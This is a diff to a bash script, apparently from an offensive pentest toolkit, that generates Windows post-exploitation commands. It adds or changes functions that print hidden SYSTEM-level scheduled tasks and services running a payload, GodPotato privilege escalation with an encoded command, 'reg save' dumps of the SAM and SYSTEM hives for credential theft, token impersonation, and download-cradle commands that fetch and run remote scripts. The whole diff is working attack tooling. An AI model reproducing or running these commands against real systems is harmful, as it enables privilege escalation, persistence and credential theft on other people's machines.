@@ -455,10 +455,11 @@ perform_wer_error_dll_hijack() {
 }
 
 perform_create_schtasks() {
+    set_windows_temp_dir
     create_run_windows_exe
     exe_filename=$run_windows_filename.exe
-    echo "schtasks /create /tn \"MyTask\" /sc minute /mo 5 /tr \"C:\\Windows\\Temp\\$exe_filename\""
-
+    output_cmd+="schtasks /create /tn \"MyTask\" /sc minute /mo 5 /tr \"$temp_dir\\$exe_filename\";"
+    echo "$output_cmd"
 }
 
 #=========================
@@ -500,23 +501,20 @@ perform_god_potato() {
         echo "Downloading GodPotato..." >> $trail_log
         wget "$god_potato_url" -O god_potato.exe >> $trail_log
     fi
-    echo 'cd C:\windows\tasks;'
-    generate_windows_download "god_potato.exe" "$temp_dir\\god_potato.exe"
+
+    generate_windows_download "god_potato.exe"
     if [[ -z "$cmd" ]]; then
         create_windows_scheduled_task_powershell
         cmd="$output_cmd"
+        cmd=$(encode_powershell "$cmd")
     fi
-    echo "$temp_dir\\god_potato.exe -cmd \"$cmd\""
-}
-
-perform_god_potato_powershell() {
-    local god_potato_url="https://github.com/BeichenDream/GodPotato/releases/download/V1.20/GodPotato-NET4.exe"
-    if [[ ! -f "god_potato.exe" ]]; then
-        echo "Downloading GodPotato..." >> $trail_log
-        wget "$god_potato_url" -O god_potato.exe >> $trail_log
+    local path
+    if [[ ! -z "$temp_dir" ]]; then
+        path="$temp_dir"
+    else
+        path="."
     fi
-    encode_binary "god_potato.exe"
-    create_powershell_assembly
+    echo "$path\\god_potato.exe -cmd \"$cmd\""
 }
 
 perform_sigma_potato() {
@@ -784,14 +782,14 @@ perform_remote_regsave() {
 
 perform_local_regsave() {
     set_windows_temp_dir
-    echo "reg save hklm\sam $temp_dir\\sam.hive"
-    echo "reg save hklm\system $temp_dir\\system.hive"
     if [ -z "$target_sam" ]; then
-        target_sam=sam.hive
+        target_sam=$target_ip.sam.hive
     fi
     if [ -z "$target_system" ]; then
-        target_system=system.hive
+        target_system=$target_ip.system.hive
     fi
+    echo "reg save hklm\sam $temp_dir\\$target_sam"
+    echo "reg save hklm\system $temp_dir\\$target_system"
     upload_file "$target_sam" "$temp_dir\\$target_sam"
     upload_file "$target_system" "$temp_dir\\$target_system"
 }
@@ -816,8 +814,11 @@ perform_shadowcopy() {
 }
 
 create_windows_scheduled_task() {
+    if [[ ! -f random.txt ]]; then
+        echo $RANDOM > random.txt
+    fi
     if [[ -z "$task_name" ]]; then
-        task_name="MyTask$RANDOM"
+        task_name="MyTask$(cat random.txt)"
     fi
     if [[ -z "$cmd" ]]; then
         create_powershell_interactive_shell_memory
@@ -830,12 +831,16 @@ create_windows_scheduled_task() {
 }
 
 create_windows_scheduled_task_powershell() {
+
+    if [[ ! -f random.txt ]]; then
+        echo $RANDOM > random.txt
+    fi
     if [[ -z "$task_name" ]]; then
-        task_name="MyTask$RANDOM"
+        task_name="MyTask$(cat random.txt)"
     fi
     if [[ -z "$cmd" ]]; then
         local encoding_type="short"
-        create_powershell_interactive_shell_memory
+        set_powershell_interactive_shell_memory
         cmd=$(encode_powershell "$cmd")
     fi
     local powershell_command_option=""
@@ -844,12 +849,20 @@ create_windows_scheduled_task_powershell() {
     else
         powershell_command_option="-Command $cmd"
     fi
+    if [[ -z $target_principal ]]; then
+        target_principal="NT AUTHORITY\\SYSTEM"
+    fi
     local powershell_command="\$SAction = New-ScheduledTaskAction -Execute \"powershell.exe\" -Argument \"-NoProfile -WindowStyle Hidden $powershell_command_option\";
-\$Trigger = New-ScheduledTaskTrigger -Once -At (Get-Date) -RepetitionInterval (New-TimeSpan -Minutes 5);
-\$Principal = New-ScheduledTaskPrincipal -UserId \"NT AUTHORITY\SYSTEM\" -LogonType ServiceAccount -RunLevel Highest;
+\$Trigger = New-ScheduledTaskTrigger -Once -At (Get-Date).AddMinutes(1) -RepetitionInterval (New-TimeSpan -Minutes 5);
+\$Principal = New-ScheduledTaskPrincipal -UserId \"$target_principal\" -LogonType ServiceAccount -RunLevel Highest;
 Register-ScheduledTask -Action \$SAction -Trigger \$Trigger -Principal \$Principal -TaskName $task_name;"
-    echo "$powershell_command" > schedule_$task_name.ps1
-    output_cmd=$(generate_iwr_cradle "schedule_$task_name.ps1")
+    if [[ -z $target_ip ]]; then
+        target_ip=$ip
+        echo "Target IP is set to $target_ip"
+    fi
+    local target_ps_file="schedule_${task_name}_${target_ip}.ps1"
+    echo "$powershell_command" > "$target_ps_file"
+    output_cmd=$(generate_iwr_cradle "$target_ps_file")
     echo "$output_cmd"
 }
 
@@ -873,4 +886,27 @@ get_impersonation_token_manipulation() {
         return 1
     fi
     echo "Invoke-TokenManipulation -ImpersonateUser $domain\\$username"
+}
+
+create_modify_service() {
+    set_windows_temp_dir
+    local service_name="$1"
+    if [[ -z "$service_name" ]]; then
+        echo "Service name is required"
+        return 1
+    fi
+    if [[ -z $payload_output ]]; then
+        echo "Payload output is required"
+        return 1
+    fi
+    if [[ -z $binary_arguments ]]; then
+        binary_arguments="--service"
+    fi
+    local binary_name=$(basename "$payload_output")
+    echo "sc.exe --% create $service_name binPath= \"\\\"$temp_dir\\$(basename "$binary_name")\\\" $binary_arguments\""
+    echo "sc.exe --% config $service_name binPath= \"\\\"$temp_dir\\$(basename $binary_name)\\\" $binary_arguments\""
+    echo "sc.exe config $service_name start= auto"
+    echo "sc.exe config $service_name obj= LocalSystem"
+    echo "sc.exe start $service_name"
+    echo "sc.exe sidtype $service_name none"
 }
